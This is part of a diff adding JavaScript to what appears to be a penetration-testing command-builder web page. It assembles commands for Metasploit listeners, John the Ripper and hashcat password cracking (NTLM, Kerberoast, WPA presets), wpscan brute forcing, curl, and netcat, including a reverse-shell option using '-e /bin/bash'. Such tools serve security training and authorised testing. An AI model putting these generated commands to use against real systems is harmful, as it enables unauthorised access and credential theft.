+  document.getElementById('msf-listener').textContent = 'msfconsole -q -x "use exploit/multi/handler; set payload ' + payload + '; set LHOST ' + lhost + '; set LPORT ' + lport + '; run"';
+}
+
+// ===== JOHN =====
+function buildJohn() {
+  var file = document.getElementById('john-file').value;
+  var fmt = document.getElementById('john-format').value;
+  var wlSel = document.getElementById('john-wl').value;
+  var flags = [file];
+  if (fmt) flags.push(fmt);
+  if (wlSel) flags.push('--wordlist=' + wlSel);
+  if (document.getElementById('john-rules').checked) flags.push('--rules');
+  if (document.getElementById('john-show').checked) flags.push('--show');
+  if (document.getElementById('john-fork').checked) flags.push('--fork=4');
+  document.getElementById('john-cmd').textContent = 'john ' + flags.join(' ');
+}
+
+function setJohnHelper(tool) {
+  var helpers = {
+    zip2john: 'zip2john protected.zip > hashes.txt\njohn hashes.txt --wordlist=/usr/share/wordlists/rockyou.txt',
+    pdf2john: 'pdf2john.pl protected.pdf > hashes.txt\njohn hashes.txt --wordlist=/usr/share/wordlists/rockyou.txt',
+    ssh2john: 'ssh2john id_rsa > hashes.txt\njohn hashes.txt --wordlist=/usr/share/wordlists/rockyou.txt',
+    rar2john: 'rar2john protected.rar > hashes.txt\njohn hashes.txt --wordlist=/usr/share/wordlists/rockyou.txt'
+  };
+  document.getElementById('john-cmd').textContent = helpers[tool] || '';
+}
+
+// ===== HASHCAT =====
+function buildHc() {
+  var mode = document.getElementById('hc-mode').value;
+  var attack = document.getElementById('hc-attack').value;
+  var hash = document.getElementById('hc-hash').value;
+  var wl = document.getElementById('hc-wl').value;
+  var flags = ['-m', mode, '-a', attack, hash, wl];
+  if (document.getElementById('hc-rules').checked) flags.push('-r rules/best64.rule');
+  if (document.getElementById('hc-o').checked) flags.push('-o cracked.txt');
+  if (document.getElementById('hc-show').checked) flags.push('--show');
+  if (document.getElementById('hc-force').checked) flags.push('--force');
+  document.getElementById('hc-cmd').textContent = 'hashcat ' + flags.join(' ');
+}
+
+function applyHcPreset(p) {
+  if (p === 'ntlm') { document.getElementById('hc-mode').value='1000'; document.getElementById('hc-attack').value='0'; }
+  else if (p === 'kerberoast') { document.getElementById('hc-mode').value='13100'; document.getElementById('hc-attack').value='0'; document.getElementById('hc-rules').checked=true; }
+  else if (p === 'wpa') { document.getElementById('hc-mode').value='22000'; document.getElementById('hc-hash').value='capture.hccapx'; }
+  else if (p === 'mask') { document.getElementById('hc-attack').value='3'; document.getElementById('hc-wl').value='?u?l?l?l?d?d?d?s'; document.getElementById('hc-cmd').textContent='hashcat -m 0 -a 3 hashes.txt ?u?l?l?l?d?d?d?s'; return; }
+  buildHc();
+}
+
+// ===== WPSCAN =====
+function buildWp() {
+  var url = document.getElementById('wp-url').value;
+  var token = document.getElementById('wp-token').value;
+  var flags = ['--url', url];
+  var e = [];
+  if (document.getElementById('wp-u').checked) e.push('u');
+  if (document.getElementById('wp-p').checked) e.push('p');
+  if (document.getElementById('wp-t').checked) e.push('t');
+  if (document.getElementById('wp-vp').checked) e.push('vp');
+  if (e.length) flags.push('-e', e.join(','));
+  if (document.getElementById('wp-aggr').checked) flags.push('--plugins-detection aggressive');
+  if (document.getElementById('wp-brute').checked) flags.push('-P /usr/share/wordlists/rockyou.txt');
+  if (token) flags.push('--api-token', token);
+  document.getElementById('wp-cmd').textContent = 'wpscan ' + flags.join(' ');
+}
+
+// ===== NETCAT =====
+function buildNc() {
+  var mode = document.getElementById('nc-mode').value;
+  var host = document.getElementById('nc-host').value;
+  var port = document.getElementById('nc-port').value;
+  var file = document.getElementById('nc-file').value;
+  var v = document.getElementById('nc-v').checked ? '-v' : '';
+  var e = document.getElementById('nc-e').checked ? '-e /bin/bash' : '';
+  var cmd = '';
+  if (mode === 'listen') cmd = 'nc -lvnp ' + port + (v ? ' ' + v : '');
+  else if (mode === 'connect') cmd = 'nc ' + (v ? v + ' ' : '') + host + ' ' + port + (e ? ' ' + e : '');
+  else if (mode === 'transfer_send') cmd = 'nc -lvnp ' + port + ' < ' + file + '\n# Alıcıda:\nnc ' + host + ' ' + port + ' > ' + file;
+  else if (mode === 'transfer_recv') cmd = 'nc ' + host + ' ' + port + ' > ' + file + '\n# Göndericinde:\nnc -lvnp ' + port + ' < ' + file;
+  else if (mode === 'port_scan') cmd = 'nc -zv ' + host + ' 1-1000';
+  else if (mode === 'banner') cmd = 'nc -w 3 ' + host + ' ' + port;
+  document.getElementById('nc-cmd').textContent = cmd;
+}
+
+function setNcCmd(cmd) { document.getElementById('nc-cmd').textContent = cmd; }
+
+// ===== CURL =====
+function buildCurl() {
+  var url = document.getElementById('curl-url').value;
+  var method = document.getElementById('curl-method').value;
+  var data = document.getElementById('curl-data').value;
+  var header = document.getElementById('curl-header').value;
+  var cookie = document.getElementById('curl-cookie').value;
+  var flags = [];
+  if (document.getElementById('curl-L').checked) flags.push('-L');
+  if (document.getElementById('curl-k').checked) flags.push('-k');
+  if (document.getElementById('curl-v').checked) flags.push('-v');
+  if (document.getElementById('curl-I').checked) flags.push('-I');
+  if (method !== 'GET') flags.push('-X', method);
+  if (document.getElementById('curl-json').checked) flags.push('-H "Content-Type: application/json"');
+  if (header) flags.push('-H "' + header + '"');
+  if (cookie) flags.push('-b "' + cookie + '"');
+  if (data) flags.push('-d \'' + data + '\'');
+  if (document.getElementById('curl-proxy').checked) flags.push('--proxy 127.0.0.1:8080');
+  flags.push(url);
+  document.getElementById('curl-cmd').textContent = 'curl ' + flags.join(' ');
+}
+
+function setCurlCmd(cmd) { document.getElementById('curl-cmd').textContent = cmd; }
+
+// INIT
+buildNmap(); buildSql(); buildGob(); buildHyd(); buildNik(); buildFfuf(); buildMsf(); buildJohn(); buildHc(); buildWp(); buildNc(); buildCurl();
+</script>
+</body>
+</html>
